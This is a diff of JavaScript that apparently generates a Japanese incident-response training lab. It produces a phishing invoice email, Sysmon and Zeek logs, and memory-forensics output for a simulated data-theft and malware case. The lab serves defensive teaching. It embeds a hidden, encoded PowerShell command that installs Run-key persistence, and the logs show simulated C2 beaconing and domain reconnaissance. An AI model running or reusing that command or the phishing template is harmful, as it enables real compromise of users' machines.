+ [6,'https://dropvault.example/upload?session=7f3k','アップロード中… - DropVault',1,J(2026,11,20,22,12,48)],
+ [7,'https://dropvault.example/share/7f3k9q','共有リンクを作成しました - DropVault',1,J(2026,11,20,22,13,30)],
+ [8,'https://www.search.example/search?q=ブラウザ+履歴+削除+方法','ブラウザ 履歴 削除 方法 - 検索',1,J(2026,11,20,22,14,10)],
+].map(r=>({id:r[0],url:r[1],title:r[2],vc:r[3],t:r[4],raw:toWebkit(r[4])}));
+const csvQ=s=>/[",]/.test(s)?'"'+s.replace(/"/g,'""')+'"':s;
+EV.sort((x,y)=>x[0]-y[0]);
+const EVCSV='TimeCreated,EventId,Provider,Computer,Message\n'+EV.map(r=>[fmt(r[0]*1000,'UTC').replace(' ','T')+'Z',r[1],r[2],'SATO-PC',csvQ(r[3])].join(',')).join('\n')+'\n';
+const HISTDB=(()=>{const u=new Uint8Array(4096);u.set(enc.encode('SQLite format 3\0'));u[16]=0x10;u[17]=0;u[18]=1;u[19]=1;let o=100;for(const h of HIST){const s=enc.encode(h.url+h.title);if(o+s.length<4090){u.set(s,o+400);o+=s.length+3}}return u})();
+
+/* ========= 事件B:マルウェア感染のデータ ========= */
+const catU=(...a)=>{const o=new Uint8Array(a.reduce((s,x)=>s+x.length,0));let k=0;for(const x of a){o.set(x,k);k+=x.length}return o};
+function crc32(u){let t=crc32.t;if(!t){t=crc32.t=new Int32Array(256);for(let n=0;n<256;n++){let c=n;for(let k=0;k<8;k++)c=c&1?0xEDB88320^(c>>>1):c>>>1;t[n]=c}}let c=-1;for(let i=0;i<u.length;i++)c=t[(c^u[i])&255]^(c>>>8);return (c^-1)>>>0}
+function zipStore(name,data,[y,mo,d,h,mi,sec]){const nm=enc.encode(name),crc=crc32(data),dd=((y-1980)<<9)|(mo<<5)|d,tt=(h<<11)|(mi<<5)|(sec>>1);
+ const lh=new Uint8Array(30+nm.length),lv=new DataView(lh.buffer);lv.setUint32(0,0x04034b50,true);lv.setUint16(4,20,true);lv.setUint16(10,tt,true);lv.setUint16(12,dd,true);lv.setUint32(14,crc,true);lv.setUint32(18,data.length,true);lv.setUint32(22,data.length,true);lv.setUint16(26,nm.length,true);lh.set(nm,30);
+ const ch=new Uint8Array(46+nm.length),cv=new DataView(ch.buffer);cv.setUint32(0,0x02014b50,true);cv.setUint16(4,20,true);cv.setUint16(6,20,true);cv.setUint16(12,tt,true);cv.setUint16(14,dd,true);cv.setUint32(16,crc,true);cv.setUint32(20,data.length,true);cv.setUint32(24,data.length,true);cv.setUint16(28,nm.length,true);ch.set(nm,46);
+ const eo=new Uint8Array(22),ev=new DataView(eo.buffer);ev.setUint32(0,0x06054b50,true);ev.setUint16(8,1,true);ev.setUint16(10,1,true);ev.setUint32(12,ch.length,true);ev.setUint32(16,lh.length+data.length,true);
+ return catU(lh,data,ch,eo)}
+function zipRead(u){let e=-1;for(let i=u.length-22;i>=Math.max(0,u.length-65557);i--)if(u[i]===0x50&&u[i+1]===0x4B&&u[i+2]===5&&u[i+3]===6){e=i;break}if(e<0)throw Error('ZIP の終端レコードが見つかりません');
+ const dv=new DataView(u.buffer,u.byteOffset,u.byteLength),n=dv.getUint16(e+10,true);let o=dv.getUint32(e+16,true);const out=[];
+ for(let k=0;k<n;k++){if(dv.getUint32(o,true)!==0x02014b50)throw Error('セントラルディレクトリが壊れています');const m=dv.getUint16(o+10,true),tt=dv.getUint16(o+12,true),dd=dv.getUint16(o+14,true),cs=dv.getUint32(o+20,true),us=dv.getUint32(o+24,true),nl=dv.getUint16(o+28,true),el=dv.getUint16(o+30,true),cl=dv.getUint16(o+32,true),lo=dv.getUint32(o+42,true);
+  const name=dec.decode(u.slice(o+46,o+46+nl)),ds=lo+30+dv.getUint16(lo+26,true)+dv.getUint16(lo+28,true);
+  out.push({name,m,us,cs,date:`${(dd>>9)+1980}-${pad(dd>>5&15)}-${pad(dd&31)}`,time:`${pad(tt>>11)}:${pad(tt>>5&63)}`,data:u.slice(ds,ds+cs)});o+=46+nl+el+cl}
+ return out}
+const U16=s=>{const u=new Uint8Array(s.length*2);for(let i=0;i<s.length;i++){u[i*2]=s.charCodeAt(i)&255;u[i*2+1]=s.charCodeAt(i)>>8}return u};
+const b64e=u=>btoa(latin1(u));
+const mimeW=s=>`=?UTF-8?B?${b64e(enc.encode(s))}?=`;
+const TMPX='C:\\Users\\sato\\AppData\\Local\\Temp\\Temp1_Seikyusho_202611.zip\\Seikyusho_202611.pdf.exe',PERS='C:\\Users\\sato\\AppData\\Roaming\\Microsoft\\svchost_upd.exe';
+const ZIPB=zipStore('Seikyusho_202611.pdf.exe',SAMPLE,[2026,11,19,10,20,0]);
+const BOUND='----=_Part_7731_20261119';
+const EML=`Return-Path: <bounce-7731@c0rp-billing.example>
+Received: from mx01.corp.example (mx01.corp.example [10.20.0.25])
+	by mbx02.corp.example (Postfix) with LMTP id 6Fq2Lk;
+	Thu, 19 Nov 2026 10:31:12 +0900 (JST)
+Received: from mail.c0rp-billing.example (mail.c0rp-billing.example [198.51.100.23])
+	by mx01.corp.example (Postfix) with ESMTPS id 4Rk9Zp1x7Qz9t
+	for <sato@corp.example>; Thu, 19 Nov 2026 10:31:10 +0900 (JST)
+Authentication-Results: mx01.corp.example;
+	spf=fail (sender IP is 198.51.100.23) smtp.mailfrom=c0rp-billing.example;
+	dkim=none (message not signed);
+	dmarc=fail action=none header.from=corp.example
+From: ${mimeW('経理部 請求書担当')} <billing@corp.example>
+Reply-To: <billing-support@c0rp-billing.example>
+To: sato@corp.example
+Subject: ${mimeW('【至急】11月分 試作部品 請求書の承認依頼')}
+Date: Thu, 19 Nov 2026 10:31:05 +0900
+Message-ID: <20261119013105.7731@mail.c0rp-billing.example>
+X-Mailer: Microsoft Outlook 16.0
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="${BOUND}"
+
+--${BOUND}
+Content-Type: text/plain; charset="UTF-8"
+Content-Transfer-Encoding: 8bit
+
+佐藤 様
+
+いつもお世話になっております。経理部 請求書担当です。
+研究開発部でご発注の試作部品(11月分)の請求書を送付いたします。
+本日中に内容をご確認のうえ、添付ファイルを開いて承認手続きをお願いいたします。
+
+※ファイルが開けない場合は、ZIP を開いて中のファイルをダブルクリックしてください。
+
+経理部 請求書担当
+billing@corp.example
+
+--${BOUND}
+Content-Type: application/zip; name="Seikyusho_202611.zip"
+Content-Disposition: attachment; filename="Seikyusho_202611.zip"
+Content-Transfer-Encoding: base64
+
+${b64e(ZIPB).match(/.{1,76}/g).join('\n')}
+--${BOUND}--
+`;
+const PS=`$p="$env:APPDATA\\Microsoft\\svchost_upd.exe";Copy-Item "$env:TEMP\\Temp1_Seikyusho_202611.zip\\Seikyusho_202611.pdf.exe" $p;Set-ItemProperty -Path "HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" -Name "OneDriveSync" -Value $p;Start-Process $p`;
+const PSB64=b64e(U16(PS));
+const JB=(h,mi,sc)=>J(2026,11,19,h,mi,sc);
+const isoZ=s=>fmt(s*1000,'UTC').replace(' ','T')+'Z';
+function mkSysmon(sh){const SID='S-1-5-21-3623811015-3361044348-30300820-1013';
+ const PC=(img,par,cmd,extra='')=>`ParentImage: ${par}; CommandLine: ${cmd}; User: CORP\\sato${extra}`;
+ const R=[
+ [JB(9,2,11),1,'Process Create','C:\\Users\\sato\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe',PC(0,'C:\\Windows\\explorer.exe','"OneDrive.exe" /background')],
+ [JB(9,3,40),1,'Process Create','C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE',PC(0,'C:\\Windows\\explorer.exe','"OUTLOOK.EXE"')],
+ [JB(9,15,2),3,'Network connection detected','C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe','DestinationIp: 192.0.2.80; DestinationPort: 443; DestinationHostname: outlook.office.example'],
+ [JB(10,12,30),1,'Process Create','C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE',PC(0,'C:\\Windows\\explorer.exe','"EXCEL.EXE" "C:\\Users\\sato\\Documents\\AURORA_試作評価.xlsx"')],
+ [JB(10,38,40),11,'File created','C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE','TargetFilename: C:\\Users\\sato\\AppData\\Local\\Microsoft\\Windows\\INetCache\\Content.Outlook\\7KQ2Z1XP\\Seikyusho_202611.zip'],
+ [JB(10,39,5),11,'File created','C:\\Windows\\explorer.exe','TargetFilename: '+TMPX],
+ [JB(10,39,12),1,'Process Create',TMPX,PC(0,'C:\\Windows\\explorer.exe',`"${TMPX}"`,`; Hashes: SHA256=${sh.toUpperCase()}`)],
+ [JB(10,39,14),22,'Dns query',TMPX,`QueryName: ${C2D}; QueryStatus: 0; QueryResults: ::ffff:${C2IP};`],
+ [JB(10,39,15),3,'Network connection detected',TMPX,`DestinationIp: ${C2IP}; DestinationPort: 80; DestinationHostname: ${C2D}`],
+ [JB(10,39,20),1,'Process Create','C:\\Windows\\System32\\cmd.exe',PC(0,TMPX,`cmd.exe /c powershell -nop -w hidden -enc ${PSB64}`)],
+ [JB(10,39,21),1,'Process Create','C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe',PC(0,'C:\\Windows\\System32\\cmd.exe',`powershell -nop -w hidden -enc ${PSB64}`)],
+ [JB(10,39,23),11,'File created','C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe','TargetFilename: '+PERS],
+ [JB(10,39,24),13,'Registry value set','C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe',`EventType: SetValue; TargetObject: HKU\\${SID}\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveSync; Details: ${PERS}`],
+ [JB(10,39,25),1,'Process Create',PERS,PC(0,'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe',`"${PERS}"`,`; Hashes: SHA256=${sh.toUpperCase()}`)],
+ [JB(10,40,15),3,'Network connection detected',PERS,`DestinationIp: ${C2IP}; DestinationPort: 80; DestinationHostname: ${C2D}`],
+ [JB(10,52,30),1,'Process Create','C:\\Windows\\System32\\cmd.exe',PC(0,PERS,'cmd.exe /c whoami /all')],
+ [JB(10,52,31),1,'Process Create','C:\\Windows\\System32\\whoami.exe',PC(0,'C:\\Windows\\System32\\cmd.exe','whoami /all')],
+ [JB(10,52,40),1,'Process Create','C:\\Windows\\System32\\ipconfig.exe',PC(0,'C:\\Windows\\System32\\cmd.exe','ipconfig /all')],
+ [JB(10,53,2),1,'Process Create','C:\\Windows\\System32\\net.exe',PC(0,'C:\\Windows\\System32\\cmd.exe','net group "domain admins" /domain')],
+ [JB(11,5,0),1,'Process Create','C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe',PC(0,'C:\\Windows\\explorer.exe','"chrome.exe"')],
+ [JB(11,31,9),3,'Network connection detected','C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE','DestinationIp: 192.0.2.80; DestinationPort: 443; DestinationHostname: outlook.office.example']];
+ return 'TimeCreated,EventId,Task,Image,Details\n'+R.map(r=>[isoZ(r[0]),r[1],r[2],csvQ(r[3]),csvQ(r[4])].join(',')).join('\n')+'\n'}
+function mkZeek(){const r=rng(77),H='10.20.5.107',uid=()=>'C'+Array.from({length:17},()=>'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789'[r()*62|0]).join('');
+ const conn=[],dns=[],http=[],T0=JB(10,0,0),T1=JB(12,0,0);let port=49800;
+ const NS=[['outlook.office.example','192.0.2.80'],['teams.chat.example','192.0.2.81'],['cdn.assets.example','198.51.100.200'],['ocsp.pki.example','192.0.2.50'],['wpad.corp.example',null],['fileshare.corp.example','10.20.0.30'],['www.search.example','198.51.100.120']];
+ const q=(t,name,ans)=>{const u=uid(),p=50000+(r()*15000|0);dns.push([t.toFixed(6),u,H,p,'10.20.0.10',53,'udp',r()*65535|0,name,'C_INTERNET','A',ans?'NOERROR':'NXDOMAIN',ans||'-',ans?'300.000000':'-']);conn.push([t.toFixed(6),u,H,p,'10.20.0.10',53,'udp','dns',(r()*.01).toFixed(6),36+(r()*20|0),ans?52+(r()*30|0):36,'SF'])};
+ for(let i=0;i<95;i++){const [n,a]=NS[r()*NS.length|0];q(T0+r()*(T1-T0),n,a)}
+ for(let t=JB(10,39,14);t<T1;t+=600)q(t+r()*.3,C2D,C2IP);
+ for(let i=0;i<42;i++){const [n,a]=NS[[0,0,1,1,2,6][r()*6|0]],t=T0+r()*(T1-T0);conn.push([t.toFixed(6),uid(),H,port++,a,443,'tcp','ssl',(r()*40).toFixed(6),800+(r()*20000|0),2000+(r()*400000|0),'SF'])}
+ for(let i=0;i<6;i++){const t=T0+r()*(T1-T0),u=uid(),p=port++;conn.push([t.toFixed(6),u,H,p,'192.0.2.50',80,'tcp','http','0.041200',412,1534,'SF']);http.push([t.toFixed(6),u,H,p,'192.0.2.50',80,'GET','ocsp.pki.example','/ocsp/MFEwTzBNMEswSTAJBgUrDgMCGgUABBQ','-','Microsoft-CryptoAPI/10.0',0,1534,200])}
+ for(let i=0,t=JB(10,39,15);t<T1;i++,t+=60){const ts=t+.18+r()*.35,u=uid(),p=port++,big=i===41,ob=big?2451882:228+(r()*30|0),rb=i===13?412:48;
+  conn.push([ts.toFixed(6),u,H,p,C2IP,80,'tcp','http',(big?14.21+r():.08+r()*.12).toFixed(6),ob+160,rb+190,'SF']);
+  http.push([ts.toFixed(6),u,H,p,C2IP,80,i?'POST':'GET',C2D,i?'/gate.php':'/gate.php?id=SATO-PC-8f3a2c&os=win10','-',UA,i?ob:0,rb,200])}
+ const Z=(path,fields,types,rows)=>`#separator \\x09\n#set_separator\t,\n#empty_field\t(empty)\n#unset_field\t-\n#path\t${path}\n#open\t2026-11-19-10-00-00\n#fields\t${fields.join('\t')}\n#types\t${types.join('\t')}\n`+rows.sort((a,b)=>a[0]-b[0]).map(x=>x.join('\t')).join('\n')+'\n#close\t2026-11-19-12-00-00\n';
+ return {conn:Z('conn',['ts','uid','id.orig_h','id.orig_p','id.resp_h','id.resp_p','proto','service','duration','orig_bytes','resp_bytes','conn_state'],['time','string','addr','port','addr','port','enum','string','interval','count','count','string'],conn),
+  dns:Z('dns',['ts','uid','id.orig_h','id.orig_p','id.resp_h','id.resp_p','proto','trans_id','query','qclass_name','qtype_name','rcode_name','answers','TTLs'],['time','string','addr','port','addr','port','enum','count','string','string','string','string','vector[string]','vector[interval]'],dns),
+  http:Z('http',['ts','uid','id.orig_h','id.orig_p','id.resp_h','id.resp_p','method','host','uri','referrer','user_agent','request_body_len','response_body_len','status_code'],['time','string','addr','port','addr','port','string','string','string','string','string','count','count','count'],http)}}
+const ZEEK=mkZeek();
+let SAMPLE_H='';
+const README_B=`追加収集(マルウェア調査の分岐)
+  collection.txt    追加収集の記録
+  manifest.sha256   追加収集ファイルのハッシュ一覧(sha256sum -c で検証)
+  invoice.eml       sato のメールボックスから見つかった不審メール
+  sysmon.csv        SATO-PC の Sysmon ログ(CSV 化。2026-11-19、時刻は UTC)
+  conn.log          ネットワーク監視(Zeek)の接続ログ(11/19 10:00〜12:00、ts は Unix 秒)
+  dns.log           同 DNS ログ
+  http.log          同 HTTP ログ
+検体を実行する機能はありません(このラボの検体は実行できないダミーです)。
+`;
+async function addBranch(){if(VFS['invoice.eml'])return;
+ const files={'invoice.eml':EML,'sysmon.csv':mkSysmon(SAMPLE_H),'conn.log':ZEEK.conn,'dns.log':ZEEK.dns,'http.log':ZEEK.http};
+ put('README.txt',README+'\n'+README_B,1);
+ put('collection.txt',`追加収集記録\n------------------------------------------------\n事件番号   : 2026-1120(分岐調査)\n対象端末   : SATO-PC(sato、10.20.5.107)\n収集日時   : 2026-11-23 15:40 JST\n収集者     : CSIRT 解析担当\n経緯       : 情報持ち出しの解析中、外部 203.0.113.45 への定期的な通信と\n             不審な実行ファイル svchost_upd.exe を発見。\n             sato のメールボックス、端末の Sysmon ログ、ネットワークセンサー(Zeek)の\n             ログを追加で収集した。Zeek は痕跡の始まった 11/19 10:00〜12:00 を抽出。\n`,1);
+ let man='';for(const [n,t] of Object.entries(files)){const u=enc.encode(t);put(n,u,1);man+=`${await digest('SHA-256',u)}  ${n}\n`}
+ put('manifest.sha256',man,1)}
+
+/* ========= メモリフォレンジック(Volatility / Rekall 風) ========= */
+const SR=String.raw;
+const MEMT=J(2026,11,21,8,39,32);
+const BOOT=J(2026,11,20,8,58,30);
+let SAMPLE_SHA1='';
+const t3=s=>s==null?'N/A':fmt(s*1000,'UTC')+'.000000 UTC',t2=s=>s==null?'':fmt(s*1000,'UTC')+' UTC+0000',tr=s=>s==null?'-':fmt(s*1000,'UTC')+'Z';
+const PERS_P=SR`C:\Users\sato\AppData\Roaming\Microsoft\svchost_upd.exe`;
+const CH=SR`"C:\Program Files\Google\Chrome\Application\chrome.exe"`;
+// pid, ppid, name, 作成(JST), 終了(JST), threads, handles, session, cmdline
+const PROCS=[
+ [4,0,'System',BOOT,null,152,null,null,'Required memory at 0x20 is not valid (process exited?)'],
+ [108,4,'Registry',BOOT+2,null,4,null,null,'Required memory at 0x20 is not valid (process exited?)'],
+ [412,4,'smss.exe',BOOT+3,null,2,null,null,SR`\SystemRoot\System32\smss.exe`],
+ [548,532,'csrss.exe',BOOT+6,null,11,null,0,SR`%SystemRoot%\system32\csrss.exe ObjectDirectory=\Windows SharedSection=1024,20480,768 Windows=On SubSystemType=Windows`],
+ [624,532,'wininit.exe',BOOT+6,null,1,null,0,'wininit.exe'],
+ [700,624,'services.exe',BOOT+7,null,8,null,0,SR`C:\Windows\system32\services.exe`],
+ [716,624,'lsass.exe',BOOT+7,null,9,null,0,SR`C:\Windows\system32\lsass.exe`],
+ [860,700,'svchost.exe',BOOT+8,null,14,null,0,SR`C:\Windows\system32\svchost.exe -k DcomLaunch -p`],
+ [952,700,'svchost.exe',BOOT+8,null,11,null,0,SR`C:\Windows\system32\svchost.exe -k RPCSS -p`],
+ [1260,700,'svchost.exe',BOOT+9,null,41,null,0,SR`C:\Windows\system32\svchost.exe -k netsvcs -p`],
+ [1588,700,'svchost.exe',BOOT+9,null,6,null,0,SR`C:\Windows\system32\svchost.exe -k LocalService -p`],
+ [2488,700,'MsMpEng.exe',BOOT+14,null,27,null,0,SR`"C:\ProgramData\Microsoft\Windows Defender\platform\4.18.24090.11-0\MsMpEng.exe"`],
+ [2964,2900,'explorer.exe',J(2026,11,20,9,1,18),J(2026,11,20,18,47,31),0,null,1,SR`C:\Windows\Explorer.EXE`],
+ [3120,2964,'svchost_upd.exe',J(2026,11,20,9,1,22),J(2026,11,20,18,47,31),0,null,1,'"'+PERS_P+'"'],
+ [4120,3980,'csrss.exe',J(2026,11,20,21,58,30),null,12,null,2,SR`%SystemRoot%\system32\csrss.exe ObjectDirectory=\Windows SharedSection=1024,20480,768 Windows=On SubSystemType=Windows`],
+ [4188,3980,'winlogon.exe',J(2026,11,20,21,58,30),null,5,null,2,'winlogon.exe'],
+ [5124,5040,'explorer.exe',J(2026,11,20,22,1,10),null,71,null,2,SR`C:\Windows\Explorer.EXE`],
+ [5588,860,'RuntimeBroker.exe',J(2026,11,20,22,1,12),null,9,null,2,SR`C:\Windows\System32\RuntimeBroker.exe -Embedding`],
+ [6612,5124,'svchost_upd.exe',J(2026,11,20,22,1,15),null,6,null,2,'"'+PERS_P+'"'],
+ [5560,5124,'OneDrive.exe',J(2026,11,20,22,1,16),null,23,null,2,SR`"C:\Users\sato\AppData\Local\Microsoft\OneDrive\OneDrive.exe" /background`],
+ [7340,5124,'cmd.exe',J(2026,11,20,22,6,2),null,1,null,2,SR`"C:\Windows\system32\cmd.exe" `],
+ [7348,7340,'conhost.exe',J(2026,11,20,22,6,2),null,4,null,2,SR`\??\C:\Windows\system32\conhost.exe 0x4`],
+ [7720,7340,'Robocopy.exe',J(2026,11,20,22,7,30),J(2026,11,20,22,8,12),0,null,2,SR`robocopy  \\fs01\projects\AURORA E:\AURORA /E`],
+ [6880,5124,'chrome.exe',J(2026,11,20,22,9,58),null,32,null,2,CH],
+ [6920,6880,'chrome.exe',J(2026,11,20,22,9,58),null,14,null,2,CH+' --type=utility --utility-sub-type=network.mojom.NetworkService'],
+ [7016,6880,'chrome.exe',J(2026,11,20,22,9,59),null,18,null,2,CH+' --type=renderer'],
+ [7904,6612,'cmd.exe',J(2026,11,21,1,10,4),null,1,null,2,SR`"C:\Windows\system32\cmd.exe" /Q`],
+ [7912,7904,'conhost.exe',J(2026,11,21,1,10,4),null,3,null,2,SR`\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1`],
+ [7930,7904,'whoami.exe',J(2026,11,21,1,10,12),J(2026,11,21,1,10,12),0,null,2,'whoami'],
+ [7944,7904,'ARP.EXE',J(2026,11,21,1,10,40),J(2026,11,21,1,10,40),0,null,2,'arp -a'],
+ [7952,7904,'nltest.exe',J(2026,11,21,1,11,2),J(2026,11,21,1,11,3),0,null,2,'nltest /dclist:corp.example'],
+ [8020,7904,'PING.EXE',J(2026,11,21,1,13,49),J(2026,11,21,1,13,49),0,null,2,'ping -n 1 -w 100 10.20.0.254'],
+ [8032,7904,'net.exe',J(2026,11,21,1,15,20),J(2026,11,21,1,15,21),0,null,2,SR`net view \\fs01 /all`],
+ [8060,7904,'findstr.exe',J(2026,11,21,1,17,5),J(2026,11,21,1,21,44),0,null,2,'findstr'],
+ [8104,7904,'tar.exe',J(2026,11,21,1,24,10),J(2026,11,21,1,31,52),0,null,2,'tar'],
+ [8130,7904,'bitsadmin.exe',J(2026,11,21,1,33,5),J(2026,11,21,1,33,9),0,null,2,'bitsadmin'],
+ [8140,7904,'curl.exe',J(2026,11,21,1,35,40),J(2026,11,21,1,37,12),0,null,2,'curl.exe'],
+ [8270,8240,'explorer.exe',J(2026,11,21,8,36,40),null,58,null,3,SR`C:\Windows\Explorer.EXE`],
+ [8312,8270,'cmd.exe',J(2026,11,21,8,38,55),null,1,null,3,SR`"C:\Windows\system32\cmd.exe" `],
+ [8320,8312,'conhost.exe',J(2026,11,21,8,38,55),null,4,null,3,SR`\??\C:\Windows\system32\conhost.exe 0x4`],
+ [8350,8312,'winpmem_mini_x64_rc2.exe',J(2026,11,21,8,39,31),null,3,null,3,SR`winpmem_mini_x64_rc2.exe D:\SATO-PC\memory.raw`],
+].map(([pid,ppid,n,c,x,th,hd,s,cmd])=>({pid,ppid,n,c,x,th,hd:hd??(x?null:40+(pid*7)%900),s,cmd,off:'0xc5068'+(0x7a2c080+pid*0x1840).toString(16),poff:'0x'+(0x1d3a0080+pid*0x2e0c0).toString(16)}));
+const IFN=n=>n.slice(0,14); // EPROCESS.ImageFileName は 14 文字まで
+const LIVE=()=>PROCS.filter(p=>!p.x);
+const PN=pid=>PROCS.find(p=>p.pid===pid&&!p.x)?.n||PROCS.find(p=>p.pid===pid)?.n||'-';
+const NET=[
+ ['TCPv4','0.0.0.0',135,'0.0.0.0',0,'LISTENING',952,BOOT+9],
+ ['TCPv4','0.0.0.0',445,'0.0.0.0',0,'LISTENING',4,BOOT+10],
+ ['TCPv4','10.20.5.107',139,'0.0.0.0',0,'LISTENING',4,BOOT+12],
+ ['TCPv4','0.0.0.0',49664,'0.0.0.0',0,'LISTENING',716,BOOT+8],
+ ['TCPv4','0.0.0.0',49665,'0.0.0.0',0,'LISTENING',624,BOOT+8],
+ ['TCPv4','10.20.5.107',49702,'10.20.0.30',445,'ESTABLISHED',4,J(2026,11,20,22,4,12)],
+ ['TCPv4','10.20.5.107',49955,'192.0.2.90',443,'ESTABLISHED',5560,J(2026,11,20,22,1,40)],
+ ['TCPv4','10.20.5.107',49880,'198.51.100.77',443,'CLOSE_WAIT',6920,J(2026,11,20,22,12,47)],
+ ['TCPv4','10.20.5.107',50208,C2IP,80,'CLOSED',6612,J(2026,11,21,8,37,15)],
+ ['TCPv4','10.20.5.107',50210,C2IP,80,'CLOSED',6612,J(2026,11,21,8,38,15)],
+ ['TCPv4','10.20.5.107',50211,C2IP,80,'ESTABLISHED',6612,J(2026,11,21,8,39,15)],
+ ['TCPv4','10.20.5.107',50102,C2IP,80,'CLOSED',1260,J(2026,11,21,1,33,6)],
+ ['TCPv4','10.20.5.107',50117,C2IP,80,'CLOSED',8140,J(2026,11,21,1,35,41)],
+ ['UDPv4','0.0.0.0',5353,'*',0,'',1588,BOOT+30],
+ ['UDPv4','10.20.5.107',137,'*',0,'',4,BOOT+12],
+ ['UDPv4','0.0.0.0',5355,'*',0,'',1588,BOOT+30],
+].map(([pr,la,lp,fa,fp,stt,pid,c],i)=>({pr,la,lp,fa,fp,st:stt,pid,c,off:'0xc5068'+(0x1a4e010+i*0x2a0).toString(16)}));
+
+const AURORA_FILES=[['','aurora_spec.pdf','9.4 m'],['','aurora_bom.xlsx','412.3 k'],['','aurora_overview.pptx','6.1 m'],['','aurora_blueprint_rev3.jpg','12.5 k'],['','README.txt','2.1 k'],
+ ['図面\\','aurora_main_rev3.dwg','8.2 m'],['図面\\','aurora_sub_a.dwg','3.1 m'],['図面\\','aurora_sub_b.dwg','2.9 m'],['図面\\','aurora_frame.dwg','4.4 m'],
+ ['試作評価\\','AURORA_試作評価.xlsx','1.2 m'],['試作評価\\','test_report_01.pdf','921.0 k'],['試作評価\\','test_report_02.pdf','1.0 m'],['試作評価\\','motor_curve.csv','64.2 k'],['試作評価\\','photos.zip','402.7 k']];
+const ROBO=(()=>{let s=`-------------------------------------------------------------------------------
+   ROBOCOPY     ::     Windows の堅牢性の高いファイル コピー
+-------------------------------------------------------------------------------
+
+  開始: 2026年11月20日 22:07:30
+   コピー元 : \\\\fs01\\projects\\AURORA\\
+     コピー先 : E:\\AURORA\\
+
+    ファイル: *.*
+
+  オプション: *.* /S /E /DCOPY:DA /COPY:DAT /R:1000000 /W:30
+
+------------------------------------------------------------------------------
+`;let dir=null;for(const [d,f,z] of AURORA_FILES){if(d!==dir){dir=d;s+=`\n\t  新しいディレクトリ        ${AURORA_FILES.filter(x=>x[0]===d).length}\t\\\\fs01\\projects\\AURORA\\${d}\n`}s+=`\t    新しいファイル\t\t${z.padStart(9)}\t${f}\n`}
+ return s+`
+------------------------------------------------------------------------------
+
+                  合計     コピー済み      スキップ       不一致        失敗    Extras
+   ディレクトリ:         3         3         0         0         0         0
+     ファイル:        14        14         0         0         0         0
+      バイト:   38.09 m   38.09 m         0         0         0         0
+        時刻:   0:00:41   0:00:40                       0:00:00   0:00:00
+
+  終了: 2026年11月20日 22:08:12
+`})();
+const CON_SATO={cpid:7348,pid:7340,hist:'0x1f9c5a3e0',scr:'0x1f9c5b210',cmds:[SR`net use`,SR`dir \\fs01\projects\AURORA`,SR`robocopy \\fs01\projects\AURORA E:\AURORA /E`,SR`copy \\fs01\projects\AURORA\aurora_spec.pdf C:\Users\sato\Documents\HOLIDAY.JPG`,SR`del C:\Users\sato\Documents\TRANSFER.TXT`],
+ screen:`Microsoft Windows [Version 10.0.19045.5131]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\\Users\\sato>net use
+新しい接続は記憶されます。
+
+ステータス  ローカル名 リモート名                ネットワーク名
+-------------------------------------------------------------------------------
+OK                     \\\\fs01\\projects           Microsoft Windows Network
+コマンドは正常に終了しました。
+
+
+C:\\Users\\sato>dir \\\\fs01\\projects\\AURORA
+ ドライブ \\\\fs01\\projects のボリューム ラベルは Projects です
+ ボリューム シリアル番号は 6A1E-03F2 です
+
+ \\\\fs01\\projects\\AURORA のディレクトリ
+
+2026/11/02  15:12    <DIR>          .
+2026/11/02  15:12    <DIR>          ..
+2026/11/02  15:10         9,856,210 aurora_spec.pdf
+2026/10/28  18:40           422,190 aurora_bom.xlsx
+2026/10/30  11:05         6,396,114 aurora_overview.pptx
+2026/09/14  09:22            12,859 aurora_blueprint_rev3.jpg
+2026/09/01  10:00             2,150 README.txt
+2026/11/02  15:12    <DIR>          図面
+2026/11/02  15:12    <DIR>          試作評価
+               5 個のファイル          16,689,523 バイト
+               4 個のディレクトリ  812,334,592,000 バイトの空き領域
+
+C:\\Users\\sato>robocopy \\\\fs01\\projects\\AURORA E:\\AURORA /E
+
+${ROBO}
+C:\\Users\\sato>copy \\\\fs01\\projects\\AURORA\\aurora_spec.pdf C:\\Users\\sato\\Documents\\HOLIDAY.JPG
+        1 個のファイルをコピーしました。
+
+C:\\Users\\sato>del C:\\Users\\sato\\Documents\\TRANSFER.TXT
+
+C:\\Users\\sato>`};
+const CON_IR={cpid:8320,pid:8312,hist:'0x2a81c0b60',scr:'0x2a81c1a40',cmds:[SR`D:`,SR`dir`,SR`winpmem_mini_x64_rc2.exe D:\SATO-PC\memory.raw`],
+ screen:`Microsoft Windows [Version 10.0.19045.5131]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\\Users\\ir-admin>D:
+
+D:\\>dir
+ ドライブ D のボリューム ラベルは IR-TOOLS です
+
+2026/11/10  14:02         1,027,584 winpmem_mini_x64_rc2.exe
+2026/11/21  08:38    <DIR>          SATO-PC
+
+D:\\>winpmem_mini_x64_rc2.exe D:\\SATO-PC\\memory.raw
+WinPmem64
+Extracting driver to C:\\Users\\ir-admin\\AppData\\Local\\Temp\\pmeA1F2.tmp
+Driver Unloaded.
+Loaded Driver C:\\Users\\ir-admin\\AppData\\Local\\Temp\\pmeA1F2.tmp.
+Will write to D:\\SATO-PC\\memory.raw
+CR3: 0x00001AA000
+ 4 memory ranges:
+Start 0x00001000 - Length 0x0009E000
+Start 0x00100000 - Length 0x00002000
+Start 0x00103000 - Length 0xBFE8D000
+Start 0x100000000 - Length 0x340000000
+max_physical_memory_ 0x440000000
+Acquitision mode PTE Remapping
+Padding from 0x00000000 to 0x00001000
+`};
